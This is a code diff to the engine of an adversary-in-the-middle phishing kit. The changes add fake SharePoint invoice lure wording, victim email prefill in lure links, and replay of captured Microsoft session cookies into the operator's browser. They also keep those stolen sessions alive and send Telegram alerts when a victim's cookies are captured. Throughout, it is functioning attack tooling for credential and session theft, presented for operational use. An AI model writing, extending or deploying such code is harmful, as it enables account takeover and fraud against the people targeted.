@@ -18,6 +18,7 @@ try { const el = require('electron'); shell = (el && el.shell) || null; } catch 
 
 const { openDb } = require('./db');
 const { PhishletLoader, loadFile } = require('./phishlets/loader');
+const { sendTelegram } = require('./notify');
 
 // Generic Cloudflare API call, used only for gateway DNS. Throws on any non-2xx
 // so the caller can surface the reason (a 403 means the token lacks the scope).
@@ -52,6 +53,78 @@ function cfApi(token, method, path, body) {
 
 function publicIp() {
   return fetch('https://api.ipify.org').then((r) => r.text()).then((t) => t.trim());
+}
+
+// ------------------------------------------------------ gateway page wording
+//
+// A gateway page may carry `{{key|Default words}}` slots. `vars` (JSON in the
+// `vars` column) supplies replacements, the slot's own default fills the rest.
+// Values are escaped as text, so a field can never inject markup, and the page
+// is rendered per visit - so a wording change reaches links already sent.
+const FIELD_RE = /\{\{([A-Za-z0-9_]{1,24})\|([^}]*)\}\}/g;
+
+function escapeText(value) {
+  return String(value == null ? '' : value).replace(/[&<>"']/g, (c) => (
+    { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]
+  ));
+}
+
+function pageFields(html) {
+  const seen = new Map();
+  for (const m of String(html || '').matchAll(FIELD_RE)) {
+    if (!seen.has(m[1])) seen.set(m[1], String(m[2]).slice(0, 120));
+  }
+  return [...seen].map(([key, fallback]) => ({ key, default: fallback }));
+}
+
+function parseVars(raw) {
+  if (!raw) return {};
+  try {
+    const v = JSON.parse(String(raw));
+    return v && typeof v === 'object' && !Array.isArray(v) ? v : {};
+  } catch (err) { return {}; }
+}
+
+function fillFields(html, vars) {
+  const v = vars && typeof vars === 'object' ? vars : {};
+  return String(html || '').replace(FIELD_RE, (_m, key, fallback) => {
+    const text = String(v[key] == null ? '' : v[key]).trim();
+    return escapeText(text === '' ? fallback : text.slice(0, 200));
+  });
+}
+
+// Known wording the shipped invoice pages actually use, so an existing gateway
+// can be made editable in one click instead of by hand. Only the first
+// occurrence of each literal is converted, and only when the slot is absent.
+const KNOWN_WORDING = [
+  ['brand', 'SharePoint Document Portal'],
+  ['title', 'Invoice due'],
+  ['docName', 'Invoice.pdf'],
+  ['lede', 'An invoice has been shared with you. Click below to view it.']
+];
+
+function adoptWording(html) {
+  let out = String(html || '');
+  for (const [key, literal] of KNOWN_WORDING) {
+    if (!out.includes(literal)) continue;
+    // Replace every occurrence that is NOT already inside a slot, so a page
+    // that mentions the same words twice (tab title *and* the visible row)
+    // gets one slot per place and both move together - while a re-run over an
+    // already converted page does not nest slots.
+    let at = 0;
+    for (;;) {
+      const i = out.indexOf(literal, at);
+      if (i < 0) break;
+      const open = out.lastIndexOf('{{', i);
+      const close = out.lastIndexOf('}}', i);
+      const inside = open > -1 && open > close;
+      if (inside) { at = i + literal.length; continue; }
+      const slot = `{{${key}|${literal}}}`;
+      out = out.slice(0, i) + slot + out.slice(i + literal.length);
+      at = i + slot.length;
+    }
+  }
+  return out;
 }
 
 // Used when a gateway is created without a template: a plain, honest hand-off.
@@ -118,9 +191,16 @@ class Engine extends EventEmitter {
     // Maintenance mode: visitors are held on a "back shortly" page while replays
     // and in-flight logins still work.
     this._paused = null;
+    // Sessions this operator has already replayed via the live injector. Drives
+    // the dashboard's "NEW" tag: a session that has not been replayed yet.
+    this.replayedSessions = new Set();
     // How long new visitors stay decoyed after a burn before it is safe to
     // rotate. Overridable for a fast local burn.
     this.burnDrainMs = Number(options.burnDrainMs || process.env.SABLE_BURN_DRAIN_MS) || 5 * 60 * 1000;
+    // Telegram capture alerts: chat id + bot token (dashboard-stored wins over env).
+    this.telegramChatId = String(options.telegramChatId || process.env.SABLE_TELEGRAM_CHAT_ID || process.env.AITM_TELEGRAM_CHAT_ID || '');
+    this.telegramToken = String(options.telegramToken || process.env.SABLE_TELEGRAM_TOKEN || process.env.AITM_TELEGRAM_TOKEN || '');
+    this.telegramEnabled = !!(this.telegramChatId && this.telegramToken);
     this.started = false;
     this.requests = [];
     this.maxRequests = options.maxRequests || 500;
@@ -193,6 +273,13 @@ class Engine extends EventEmitter {
       this.emit('log', { type: 'warn', message: 'no phishlets loaded from ' + this.phishletDir });
     }
 
+    // Replay cookie resync cadence (`0` disables it). The tab is topped up from
+    // the jar this often; `/.sable/resync` walks upstream no more than the second.
+    this.resyncMs = process.env.SABLE_RESYNC_MS === '0' || process.env.AITM_RESYNC_MS === '0'
+      ? 0
+      : (Number(process.env.SABLE_RESYNC_MS || process.env.AITM_RESYNC_MS) || 10 * 60e3);
+    this.resyncRefreshMs = Number(process.env.SABLE_RESYNC_REFRESH_MS || process.env.AITM_RESYNC_REFRESH_MS) || 20 * 60e3;
+
     this.proxy = new ProxyServer({
       httpsPort: this.httpsPort,
       httpPort: this.httpPort,
@@ -206,6 +293,23 @@ class Engine extends EventEmitter {
       pauseState: () => this._paused,
       gatewayFor: (host) => this.gatewayForHost(host),
       gatewayRender: (gw) => this.gatewayRender(gw),
+      // Replay-only cookie resync: keep the operator's tab topped up from the
+      // current jar instead of making them re-copy a link when ESTSAUTH lapses.
+      resyncMs: this.resyncMs,
+      resyncRefreshMs: this.resyncRefreshMs,
+      isReplay: (id) => {
+        if (this.replayedSessions.has(id)) return true;
+        // Survive a restart: the marker is persisted on the replay hop.
+        try {
+          if (this.db.getMeta && this.db.getMeta('replay:' + id)) {
+            this.replayedSessions.add(id);
+            return true;
+          }
+        } catch (err) { /* treat as not a replay */ }
+        return false;
+      },
+      resyncCookies: (id, host) => this.resyncCookies(id, host),
+      refreshSession: (id) => this.refreshSession(id),
       phishlets: loaded,
       log: (type, detail) => this.emit('log', { type, ...detail }),
       onCapture: (capture) => this.onCapture(capture),
@@ -406,9 +510,10 @@ class Engine extends EventEmitter {
 
   // ------------------------------------------------------------------ lures
 
-  createLure({ phishlet, path: lurePath = '/', label = '', maxUses = 0, ttlMs = 0 } = {}) {
+  createLure({ phishlet, path: lurePath = '/', label = '', maxUses = 0, ttlMs = 0, email = '' } = {}) {
     if (!this.loader.get(phishlet)) throw new Error(`unknown phishlet: ${phishlet}`);
-    const token = this.lures.create({ label, target: lurePath, maxUses, ttlMs, phishlet });
+    const addr = String(email || '').trim();
+    const token = this.lures.create({ label, target: lurePath, maxUses, ttlMs, phishlet, email: addr });
     const phishHost = this.primaryHost(phishlet);
     // Carries the real port so the URL is openable as-copied. On 443 it is
     // implicit and stays clean.
@@ -420,7 +525,8 @@ class Engine extends EventEmitter {
       label,
       phishlet,
       path: lurePath,
-      url: `${base}${pathAndToken}`,
+      email: addr,
+      url: `${base}${this.prefillQuery(pathAndToken, addr)}`,
       maxUses,
       ttlMs,
       createdAt: Date.now()
@@ -440,9 +546,18 @@ class Engine extends EventEmitter {
         const port = this.httpsPort === 443 ? '' : `:${this.httpsPort}`;
         const path = l.target || '/';
         url = `https://${phishHost}${port}${path}${path.includes('?') ? '&' : '?'}l=${l.token}`;
+        url = this.prefillQuery(url, l.email || '');
       }
       return { ...l, phishlet, url };
     });
+  }
+
+  // The prefill carrier: base64url so the address survives mail clients and
+  // copy/paste without `+`, `/` or `=` mangling. The gate decodes it.
+  prefillQuery(url, email) {
+    if (!email) return url;
+    const encoded = Buffer.from(String(email), 'utf8').toString('base64url');
+    return `${url}&login_hint=${encoded}`;
   }
 
   revokeLure(token) {
@@ -664,7 +779,13 @@ class Engine extends EventEmitter {
   buildLiveContext(id) {
     const session = this.db.getSession(id);
     if (!session) throw new Error(`unknown session: ${id}`);
-    const latest = this.db.latestCookies(id);
+    let latest = this.db.latestCookies(id);
+    if (!latest && this.db.getMeta) {
+      try {
+        const src = this.db.getMeta('replaySrc:' + id);
+        if (src) latest = this.db.latestCookies(src);
+      } catch (err) { /* no source */ }
+    }
     if (!latest) throw new Error('session has no cookie snapshot yet');
     // Re-scope the captured jar to the CURRENT apex. A session captured under an
     // earlier base domain (the operator changed it) still carries that domain on
@@ -732,12 +853,28 @@ class Engine extends EventEmitter {
   // default one. Those links also get a longer window - switching windows and
   // pasting takes far longer than a click-through open.
   async openLiveSession(id, { open = true, ttlMs } = {}) {
-    const { cookies, target, targetUrl, cookieCount } = this.buildLiveContext(id);
-    const token = this.live.register({ cookies, targetUrl, phishHost: target.host, ttlMs });
+    const { session, cookies, target, targetUrl, cookieCount } = this.buildLiveContext(id);
+    const token = this.live.register({
+      cookies,
+      targetUrl,
+      phishHost: target.host,
+      ttlMs,
+      // Proxy session-cookie binding for this replay; cleared on serve so a
+      // browser that replayed before does not re-bind to the older session.
+      sidName: this.proxy ? this.proxy.sessionCookieName(session.phishlet) : '__sable_sid',
+      sidDomain: this.baseDomain || '',
+      sourceId: session.id
+    });
     const url = this.live.url(token);
     this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl, open });
+    this.replayedSessions.add(id);
     if (open) await this.openExternal(url);
     return { url, target: targetUrl, cookieCount, expiresInMs: ttlMs || this.live.ttlMs };
+  }
+
+  // Has this operator already replayed the session through the live injector?
+  hasBeenReplayed(id) {
+    return this.replayedSessions.has(id);
   }
 
   // A copied link is pasted by hand into a container, so it outlives the
@@ -774,6 +911,53 @@ class Engine extends EventEmitter {
     return { sessions: ids.length, snapshots, captures };
   }
 
+  // Build `Set-Cookie` strings from the session's CURRENT jar for `host`, so a
+  // replayed tab can be topped up in place. Host-only cookies (and `__Host-`)
+  // only go back to the host they came from; domain cookies can be set from any
+  // host under the apex. Values are the snapshot's, expiries re-planted with the
+  // same floor/horizon the live injector uses, so a near-expired nonce does not
+  // log the operator out.
+  resyncCookies(id, host) {
+    let latest = this.db.latestCookies(id);
+    if ((!latest || !Array.isArray(latest.cookies) || !latest.cookies.length) && this.db.getMeta) {
+      // A replay row seeds itself from its source; fall back to that if the seed
+      // was lost (e.g. a row created before this existed).
+      try {
+        const src = this.db.getMeta('replaySrc:' + id);
+        if (src) latest = this.db.latestCookies(src);
+      } catch (err) { /* no source */ }
+    }
+    if (!latest || !Array.isArray(latest.cookies)) return [];
+    const session = this.db.getSession(id);
+    if (!session) return [];
+    const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
+    const hostScope = Boolean(compiled && compiled.hostCookieScope);
+    const base = this.baseDomain || '';
+    const out = [];
+    const seen = new Set();
+    for (const c of latest.cookies) {
+      if (!c || !c.name || !c.value || seen.has(c.name)) continue;
+      if (/^__sable_/.test(c.name)) continue;
+      const dom = String(c.domain || '');
+      const hostOnly = !dom || hostScope || /^__Host-/.test(c.name);
+      if (hostOnly) {
+        if (c.phishHost && c.phishHost !== host) continue;
+      } else if (base && dom !== base && !host.endsWith(`.${dom}`)) {
+        continue;
+      }
+      seen.add(c.name);
+      const parts = [`${c.name}=${c.value}`, `Path=${c.path || '/'}`];
+      if (!hostOnly && dom) parts.push(`Domain=${dom}`);
+      if (c.secure !== false) parts.push('Secure');
+      if (c.httpOnly) parts.push('HttpOnly');
+      if (c.sameSite) parts.push(`SameSite=${c.sameSite}`);
+      const exp = this.live && this.live.expiryMs ? this.live.expiryMs(c) : Date.now() + 30 * 60e3;
+      parts.push(`Expires=${new Date(exp).toUTCString()}`);
+      out.push(this.proxy.persistCookie(parts.join('; ')));
+    }
+    return out;
+  }
+
   // Keep a jar warm, so Microsoft keeps sliding ESTSAUTH/ESTSAUTHPERSISTENT
   // instead of the capture dying on its own clock. One server-side hit through
   // our own proxy: the app's target loads, upstream re-issues its cookies, and
@@ -808,7 +992,7 @@ class Engine extends EventEmitter {
         if (c.secure !== false) parts.push('Secure');
         if (c.httpOnly) parts.push('HttpOnly');
         if (c.sameSite) parts.push(`SameSite=${c.sameSite}`);
-        try { liveJar.store(parts.join('; '), { baseDomain: compiled && compiled.baseDomain, origHost: c.origHost, phishHost: c.phishHost }); } catch (err) { /* keep going */ }
+        try { liveJar.store(parts.join('; '), { baseDomain: compiled && compiled.baseDomain, origHost: c.origHost, phishHost: c.phishHost, hostCookieScope: compiled && compiled.hostCookieScope }); } catch (err) { /* keep going */ }
       }
     }
     const before = new Set((this.db.latestCookies(id) || { cookies: [] }).cookies.map((c) => c.name));
@@ -840,7 +1024,7 @@ class Engine extends EventEmitter {
     const u = new URL(url);
     const path = `${u.pathname}${u.search}`;
     const cookie = [...jar].map(([n, v]) => `${n}=${v}`).join('; ');
-    if (this.refreshFetch) return this.refreshFetch(url, { cookie, path });
+    if (this.refreshFetch) return this.refreshFetch(url, { cookie, path, headers: { 'x-sable-keepalive': '1' } });
     return new Promise((resolve, reject) => {
       const req = https.request({
         host: '127.0.0.1',
@@ -854,6 +1038,9 @@ class Engine extends EventEmitter {
         headers: {
           host: u.host,
           cookie,
+          // Marks a keepalive walk: sessionFrom must NOT rotate the session on a
+          // root landing, or every refresh mints a new row and refreshes nothing.
+          'x-sable-keepalive': '1',
           accept: 'text/html,application/xhtml+xml',
           'accept-language': 'en-US,en;q=0.9',
           // Microsoft's edge answers 417 without this (proven by matrix on the
@@ -895,6 +1082,7 @@ class Engine extends EventEmitter {
     return this.db.listGateways().map((g) => ({
       id: g.id, name: g.name, host: g.host, destMode: g.dest_mode, destUrl: g.dest_url,
       ttlMs: g.ttl_ms, active: !!g.active, reauth: !!g.reauth, html: g.html, hits: g.hits, createdAt: g.created_at,
+      vars: parseVars(g.vars), fields: pageFields(g.html),
       url: this.gatewayPublicUrl(g)
     }));
   }
@@ -929,7 +1117,54 @@ class Engine extends EventEmitter {
     if (patch.ttlMs != null) next.ttl_ms = Math.max(0, Number(patch.ttlMs) || 0);
     if (patch.active != null) next.active = !!patch.active;
     if (patch.reauth != null) next.reauth = patch.reauth ? 1 : 0;
+    if (patch.vars != null || patch.html != null) {
+      // Only keys the page actually has, trimmed; blanks fall back to the
+      // default by being absent, so clearing a field restores the original.
+      // An html edit prunes too, or a removed slot would leave a dead key.
+      const source = patch.vars != null ? patch.vars : parseVars(gw.vars);
+      const allowed = new Set(pageFields(next.html != null ? next.html : gw.html).map((f) => f.key));
+      const clean = {};
+      for (const [key, value] of Object.entries(source || {})) {
+        if (!allowed.has(key)) continue;
+        const text = String(value == null ? '' : value).trim().slice(0, 200);
+        if (text) clean[key] = text;
+      }
+      next.vars = Object.keys(clean).length ? JSON.stringify(clean) : null;
+    }
     return this.db.updateGateway(id, next);
+  }
+
+  // Render a draft without persisting it, so a hand edit can be checked before
+  // it is written. Uses a placeholder destination: previewing must not mint a
+  // lure or bump the hit counter.
+  previewGateway(id, html, vars) {
+    const gw = this.db.getGateway(id);
+    if (!gw) throw new Error('unknown gateway');
+    const draft = {
+      ...gw,
+      html: html == null ? gw.html : String(html),
+      vars: vars == null ? gw.vars : (typeof vars === 'string' ? vars : JSON.stringify(vars)),
+      dest_mode: 'fixed',
+      dest_url: gw.dest_url || 'https://login.example/?l=preview'
+    };
+    const page = this.gatewayPage(draft);
+    return {
+      html: page.html,
+      dest: page.dest,
+      bytes: Buffer.byteLength(page.html),
+      fields: pageFields(draft.html)
+    };
+  }
+
+  // Turn the wording already on the page into editable slots. Idempotent, and a
+  // no-op on a page that already has some or matches none of the known strings.
+  adoptGatewayFields(id) {
+    const gw = this.db.getGateway(id);
+    if (!gw) throw new Error('unknown gateway');
+    const html = adoptWording(gw.html);
+    if (html === gw.html) return { changed: false, fields: pageFields(gw.html) };
+    this.db.updateGateway(id, { html });
+    return { changed: true, fields: pageFields(html) };
   }
 
   deleteGateway(id) {
@@ -1045,7 +1280,7 @@ class Engine extends EventEmitter {
       this.pruneGatewayLures();
     }
     const enc = Buffer.from(dest, 'utf8').toString('base64');
-    let html = String(gw.html || BLANK_GATEWAY_HTML);
+    let html = fillFields(String(gw.html || BLANK_GATEWAY_HTML), parseVars(gw.vars));
 
     // The template ships a literal `enc`; replace it so every config path agrees.
     html = html.replace(/("enc"\s*:\s*")[^"]*(")/, `$1${enc}$2`);
@@ -1429,6 +1664,7 @@ This page needs JavaScript. Continue at <a href="${dest.replace(/"/g, '&quot;')}
       sessionId: record.sessionId,
       bytes: record.bytes,
       ms: record.ms,
+      note: record.note || '',
       cloak: record.cloak || null
     });
     if (this.requests.length > this.maxRequests) this.requests.splice(0, this.requests.length - this.maxRequests);
@@ -1438,6 +1674,68 @@ This page needs JavaScript. Continue at <a href="${dest.replace(/"/g, '&quot;')}
   onCapture(capture) {
     this.emit('capture', capture);
     this.emit('sessions', this.listSessions(50));
+    // A session that submits credentials is its own capture, even if it was minted
+    // as a continuation of the previous client session. Detach it from the parent.
+    const hits = (capture && capture.hits) || [];
+    if (capture && capture.sessionId && hits.some((h) => h && h.kind === 'credential')) {
+      try {
+        if (this.db && this.db.setParent) this.db.setParent(capture.sessionId, null);
+        // A credential submit is victim activity even if a keepalive was the last
+        // touch; a keepalive's own re-capture stays silent.
+        if (this.db && this.db.touch && !capture.keepalive) this.db.touch(capture.sessionId, capture.at || Date.now());
+      } catch (e) { /* grouping only */ }
+    }
+    // Telegram alert when a capture carries cookie hits (fire-and-forget; never
+    // let a notification failure break the capture path).
+    try { Promise.resolve(this.notifyCookie(capture)).catch(() => { /* alert only */ }); } catch (e) { /* alert only */ }
+  }
+
+  // Telegram alert for a captured cookie hit (or hits).
+  //
+  // Fires only for a VICTIM session, once. An operator replay ("open live")
+  // binds its own session on a replay hop and is marked; its later refreshes
+  // stay marked, so it never pings. A victim session — credential login OR a
+  // credential-less silent-auth one — is unmarked and alerts once.
+  async notifyCookie(capture) {
+    if (!this.telegramEnabled) return { skipped: true };
+    const sessionId = capture && capture.sessionId;
+    // A keepalive walk renews cookies without a capture, so it stays silent.
+    if (capture && capture.reason === 'keepalive') return { skipped: true };
+
+    // Only a session a VICTIM used alerts. An operator replay ("open live")
+    // binds its own session on a replay hop and is marked; its later refreshes
+    // stay marked, so neither pings. A victim session — even a credential-less
+    // silent-auth one — is not marked and does alert.
+    if (sessionId) {
+      const marked = (this.db && this.db.getMeta && this.db.getMeta('replay:' + sessionId))
+        || (this.proxy && this.proxy.replaySessions && this.proxy.replaySessions.has(sessionId));
+      if (marked) return { skipped: true };
+    }
+    const hits = (capture && capture.hits) || [];
+    const cookieHits = hits.filter((h) => h && h.kind === 'cookie');
+    if (!cookieHits.length) return { skipped: true };
+    // Only alert once the jar can actually open the target: a pre-auth jar
+    // (esctx/fpc only) is not a capture, and the login flow rewrites the jar
+    // several times before ESTSAUTH lands.
+    const jar = (capture && capture.cookies) || cookieHits;
+    if (!isReady(jar, capture && capture.phishlet)) return { skipped: true };
+
+    // One ping per session: the login rewrites the jar on every hop, and a later
+    // refresh/replay of the same row must not re-alert. Persisted in meta so a
+    // restart does not re-notify either.
+    const seen = this._tgSent || (this._tgSent = new Set());
+    const persisted = sessionId && this.db && this.db.getMeta && this.db.getMeta('tg:' + sessionId);
+    if (sessionId && (seen.has(sessionId) || persisted)) return { skipped: true };
+    if (sessionId) {
+      seen.add(sessionId);
+      if (this.db && this.db.setMeta) this.db.setMeta('tg:' + sessionId, Date.now());
+    }
+
+    const text = '🍪 Cookie captured — ' + (capture.phishlet || 'unknown') + '\nsession ' + String(capture.sessionId || '').slice(0, 8) + '\n' + cookieHits.length + ' cookie hit(s) — ' + (capture.url || '');
+    const r = await sendTelegram({ chatId: this.telegramChatId, token: this.telegramToken, text });
+    if (!r.skipped && !r.ok) console.log(`[tg] send failed: ${r.error || r.status}`);
+    else if (r.ok) console.log(`[tg] cookie alert sent (${cookieHits.length} hit(s), session ${String(capture.sessionId || '').slice(0, 8)})`);
+    return r;
   }
 }
 
@@ -1458,4 +1756,4 @@ function loadFileFromText(text, baseDomain) {
   return doc;
 }
 
-module.exports = { Engine, loadFileFromText };
+module.exports = { Engine, loadFileFromText, pageFields, fillFields, adoptWording, parseVars };
